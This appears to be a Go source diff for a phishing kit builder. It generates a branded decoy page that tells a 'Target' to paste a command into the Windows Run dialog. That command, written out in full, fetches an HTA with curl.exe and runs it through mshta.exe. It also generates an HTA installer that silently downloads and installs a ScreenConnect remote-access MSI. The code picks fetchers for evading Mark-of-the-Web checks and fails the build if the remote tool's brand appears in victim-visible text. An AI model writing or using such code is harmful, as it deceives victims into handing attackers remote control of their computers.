@@ -1,0 +1,325 @@
+// Package kit is the Kit assembly boundary: the one place where a Builder
+// operation turns inputs (a local Payload MSI, a Persona, a server base URL)
+// into the complete set of artifacts an Operator hosts for an operation.
+//
+// This boundary is the only automated test seam (spec #1): tests observe what
+// lands on disk, never how it got there. The GUI (not built yet) is a thin
+// shell over Build.
+package kit
+
+import (
+	"crypto/sha256"
+	"encoding/hex"
+	"encoding/json"
+	"fmt"
+	"html"
+	"io"
+	"io/fs"
+	"os"
+	"path/filepath"
+	"strconv"
+	"strings"
+
+	"github.com/rockss111/singnedbuilder/internal/persona"
+)
+
+// Request is one Builder operation's inputs.
+type Request struct {
+	// PayloadPath is a local file: the ScreenConnect client MSI to pin.
+	PayloadPath string
+	// Persona selects which built-in Persona pack dresses the Kit.
+	Persona string
+	// ServerBaseURL is where the Operator will host site/ (no trailing slash).
+	ServerBaseURL string
+	// OutDir is the Kit directory to create.
+	OutDir string
+	// TenantStrings are operator-supplied strings (e.g., the tenant host) that
+	// must never appear in Target-visible text.
+	TenantStrings []string
+}
+
+// Result reports what the boundary produced; tests and the GUI read the
+// filesystem, so this exists mainly for operator-facing summaries.
+type Result struct {
+	KitDir        string
+	PayloadSHA256 string
+	ServerFiles   []string
+}
+
+// Build assembles the complete Kit: Decoy page, Install command, Persona
+// installer, pinned Payload copy, hash manifest, and Lure messages.
+func Build(req Request) (*Result, error) {
+	pack, err := persona.Load(req.Persona)
+	if err != nil {
+		return nil, err
+	}
+	if req.ServerBaseURL == "" {
+		return nil, fmt.Errorf("ServerBaseURL is required")
+	}
+	base := strings.TrimRight(req.ServerBaseURL, "/")
+
+	// Payload first: a broken source must fail before anything is promised.
+	digest, payloadBytes, err := pinPayload(req.PayloadPath, filepath.Join(req.OutDir, "site"), pack.PayloadFile)
+	if err != nil {
+		return nil, err
+	}
+
+	siteDir := filepath.Join(req.OutDir, "site")
+	installCmd := installCommand(base, pack.InstallerFile)
+
+	artifacts := []artifact{
+		{path: filepath.Join(siteDir, "index.html"), body: decoyPage(pack, base, installCmd)},
+		{path: filepath.Join(siteDir, pack.InstallerFile), body: personaInstaller(pack, base)},
+		{path: filepath.Join(req.OutDir, "install-command.txt"), body: installCmd + "\n"},
+		{path: filepath.Join(req.OutDir, "lure-setup-completion.txt"), body: pack.Lures["setup-completion"] + "\n"},
+		{path: filepath.Join(req.OutDir, "lure-verify-to-continue.txt"), body: pack.Lures["verify-to-continue"] + "\n"},
+	}
+	for _, a := range artifacts {
+		if err := os.MkdirAll(filepath.Dir(a.path), 0o755); err != nil {
+			return nil, fmt.Errorf("creating %s: %w", filepath.Dir(a.path), err)
+		}
+		if err := os.WriteFile(a.path, []byte(a.body), 0o644); err != nil {
+			return nil, fmt.Errorf("writing %s: %w", a.path, err)
+		}
+	}
+
+	// Masquerade check at the boundary itself: if any Target-visible text we
+	// just wrote leaks the payload's brand or the tenant, the Kit is rejected
+	// rather than shipped quietly broken (user stories 3 and 11).
+	if err := checkForbidden(req.OutDir, append([]string{"screenconnect"}, req.TenantStrings...)); err != nil {
+		return nil, err
+	}
+
+	manifest := manifest{
+		PayloadSHA256: digest,
+		PayloadBytes:  payloadBytes,
+		ServerFiles:   pack.ServerFiles,
+		ServerBaseURL: base,
+	}
+	raw, err := json.MarshalIndent(manifest, "", "  ")
+	if err != nil {
+		return nil, fmt.Errorf("encoding manifest: %w", err)
+	}
+	if err := os.WriteFile(filepath.Join(req.OutDir, "manifest.json"), append(raw, '\n'), 0o644); err != nil {
+		return nil, fmt.Errorf("writing manifest: %w", err)
+	}
+
+	return &Result{KitDir: req.OutDir, PayloadSHA256: digest, ServerFiles: pack.ServerFiles}, nil
+}
+
+type artifact struct {
+	path string
+	body string
+}
+
+type manifest struct {
+	PayloadSHA256 string   `json:"payloadSHA256"`
+	PayloadBytes  int64    `json:"payloadBytes"`
+	ServerFiles   []string `json:"serverFiles"`
+	ServerBaseURL string   `json:"serverBaseURL"`
+}
+
+// pinPayload validates the source is MSI-shaped and stores one exact copy of
+// it under a persona-named server path (ADR-0003: byte-identical, never
+// transformed). Returns the SHA-256 of the stored bytes and how many were
+// stored.
+func pinPayload(srcPath, siteDir, destName string) (sha256Hex string, copied int64, err error) {
+	src, openErr := os.Open(srcPath)
+	if openErr != nil {
+		return "", 0, fmt.Errorf("opening payload source: %w", openErr)
+	}
+	defer src.Close()
+
+	magic := make([]byte, 8)
+	if _, err := io.ReadFull(src, magic); err != nil || !isMSI(magic) {
+		return "", 0, fmt.Errorf("%s is not a valid MSI (missing OLE compound-file header)", filepath.Base(srcPath))
+	}
+	if _, err := src.Seek(0, io.SeekStart); err != nil {
+		return "", 0, fmt.Errorf("rewinding payload source: %w", err)
+	}
+
+	if err := os.MkdirAll(siteDir, 0o755); err != nil {
+		return "", 0, fmt.Errorf("creating kit directory: %w", err)
+	}
+	dst, createErr := os.Create(filepath.Join(siteDir, destName))
+	if createErr != nil {
+		return "", 0, fmt.Errorf("creating pinned payload copy: %w", createErr)
+	}
+	defer dst.Close()
+
+	hasher := sha256.New()
+	copied, err = io.Copy(io.MultiWriter(dst, hasher), src)
+	if err != nil {
+		return "", 0, fmt.Errorf("copying payload bytes: %w", err)
+	}
+	return hex.EncodeToString(hasher.Sum(nil)), copied, nil
+}
+
+func isMSI(magic []byte) bool {
+	ole := []byte{0xD0, 0xCF, 0x11, 0xE0, 0xA1, 0xB1, 0x1A, 0xE1}
+	for i, b := range ole {
+		if magic[i] != b {
+			return false
+		}
+	}
+	return true
+}
+
+// installCommand is the single line the Target pastes. It fetches the Persona
+// installer with curl.exe — one of the fetchers the Windows 10 battery
+// validated as MOTW-free (evidence-win10-20261211-01.md) — and hands it to
+// mshta.exe. bitsadmin is excluded: the battery disqualified it.
+func installCommand(base, installerFile string) string {
+	path := "%TEMP%\\" + installerFile
+	return "curl.exe -fsSL -o \"" + path + "\" \"" + base + "/" + installerFile +
+		"\" && start \"\" mshta.exe \"" + path + "\""
+}
+
+// decoyPage renders the Decoy: persona-branded instructions with a one-click
+// copy action for the Install command (ADR-0002; user story 20). It carries
+// no payload bytes and starts nothing on its own.
+func decoyPage(p *persona.Pack, base, installCmd string) string {
+	e := html.EscapeString
+	return fmt.Sprintf(`<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<title>%s</title>
+<style>
+  body { font-family: "Segoe UI", sans-serif; margin: 40px auto; max-width: 640px; color: #222; }
+  h1 { color: #b00; }
+  .cmd { background: #f3f3f3; border: 1px solid #ccc; padding: 10px; font-family: Consolas, monospace;
+         font-size: 13px; word-break: break-all; }
+  button { margin-top: 10px; padding: 8px 16px; }
+</style>
+</head>
+<body>
+<h1>%s</h1>
+<p>%s</p>
+<ol>
+  <li>Copy the line below.</li>
+  <li>Paste it into the Run dialog (press the Windows key and R together) and press Enter.</li>
+</ol>
+<div class="cmd" id="cmd">%s</div>
+<button type="button" onclick="copyCmd()">Copy</button>
+<p id="copied" hidden>Copied.</p>
+<script>
+function copyCmd() {
+  var text = document.getElementById('cmd').textContent;
+  if (navigator.clipboard && navigator.clipboard.writeText) {
+    navigator.clipboard.writeText(text);
+  } else {
+    var ta = document.createElement('textarea');
+    ta.value = text;
+    document.body.appendChild(ta);
+    ta.select();
+    document.execCommand('copy');
+    document.body.removeChild(ta);
+  }
+  document.getElementById('copied').hidden = false;
+}
+</script>
+</body>
+</html>
+`, e(p.DecoyText.Title), e(p.DecoyText.Heading), e(p.DecoyText.Description), e(installCmd))
+}
+
+// personaInstaller renders the Persona installer as an HTML Application: it
+// presents the persona-branded UI, downloads the pinned Payload with a
+// battery-validated MOTW-free fetcher (.NET WebClient via PowerShell), and
+// installs it silently with msiexec. If the download fails it shows a
+// plausible generic failure state instead of a dead window (user story 23).
+//
+// Format caveat: the HTA shape is the harness candidate for this artifact;
+// gate behavior for it specifically is measured in the #9 verification run,
+// not assumed here.
+func personaInstaller(p *persona.Pack, base string) string {
+	e := html.EscapeString
+	payloadURL := base + "/" + p.PayloadFile
+	downloadCmd := fmt.Sprintf(
+		`powershell.exe -NoProfile -NonInteractive -Command "(New-Object Net.WebClient).DownloadFile('%s', [IO.Path]::Combine($env:TEMP, '%s'))"`,
+		payloadURL, p.PayloadFile)
+	installCmdPS := fmt.Sprintf(
+		`powershell.exe -NoProfile -NonInteractive -Command "$p = Start-Process msiexec -ArgumentList '/i', [IO.Path]::Combine($env:TEMP, '%s'), '/quiet', '/norestart' -Wait -PassThru; Exit $p.ExitCode"`,
+		p.PayloadFile)
+	return fmt.Sprintf(`<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<hta:application id="oApp" applicationname="%s" borderstyle="dialog" caption="no"
+  sysmenu="no" maximizeminimize="no" scroll="no" scrollbars="no" selection="no"
+  contextmenu="no" windowstate="normal" resizeheight="0" resizeWidth="0">
+<title>%s</title>
+<style>
+  body { font-family: "Segoe UI", sans-serif; margin: 0; background: #f3f3f3; }
+  header { background: #b00; color: #fff; padding: 14px 20px; font-size: 18px; }
+  main { padding: 24px; }
+</style>
+</head>
+<body>
+<header>%s</header>
+<main>
+  <p id="status">%s</p>
+  <p id="done" hidden>%s</p>
+  <p id="failed" hidden>%s</p>
+</main>
+<script>
+(function () {
+  var sh = new ActiveXObject('WScript.Shell');
+  var ok = sh.Run(%s, 0, true);
+  if (ok === 0) {
+    ok = sh.Run(%s, 0, true);
+  }
+  if (ok === 0) {
+    document.getElementById('status').hidden = true;
+    document.getElementById('done').hidden = false;
+    setTimeout(function () { window.close(); }, 4000);
+  } else {
+    document.getElementById('status').hidden = true;
+    document.getElementById('failed').hidden = false;
+  }
+})();
+</script>
+</body>
+</html>
+`, e(p.InstallerText.WindowTitle), e(p.InstallerText.WindowTitle),
+		e(p.DisplayName), e(p.InstallerText.Progress), e(p.InstallerText.Complete), e(p.InstallerText.Failure),
+		strconv.Quote(downloadCmd), strconv.Quote(installCmdPS))
+}
+
+// checkForbidden walks the Kit and fails the build if any Target-visible text
+// (everything except the pinned Payload bytes, which legitimately embed tenant
+// configuration) contains a forbidden string.
+func checkForbidden(kitDir string, forbidden []string) error {
+	var leaks []string
+	err := filepath.WalkDir(kitDir, func(path string, d fs.DirEntry, err error) error {
+		if err != nil {
+			return err
+		}
+		if d.IsDir() || strings.HasSuffix(path, ".msi") {
+			return nil
+		}
+		data, err := os.ReadFile(path)
+		if err != nil {
+			return err
+		}
+		lower := strings.ToLower(string(data))
+		for _, bad := range forbidden {
+			if bad == "" {
+				continue
+			}
+			if strings.Contains(lower, strings.ToLower(bad)) {
+				rel, _ := filepath.Rel(kitDir, path)
+				leaks = append(leaks, fmt.Sprintf("%s contains %q", rel, bad))
+			}
+		}
+		return nil
+	})
+	if err != nil {
+		return fmt.Errorf("scanning kit for forbidden strings: %w", err)
+	}
+	if len(leaks) > 0 {
+		return fmt.Errorf("forbidden strings in Target-visible text:\n  %s", strings.Join(leaks, "\n  "))
+	}
+	return nil
+}
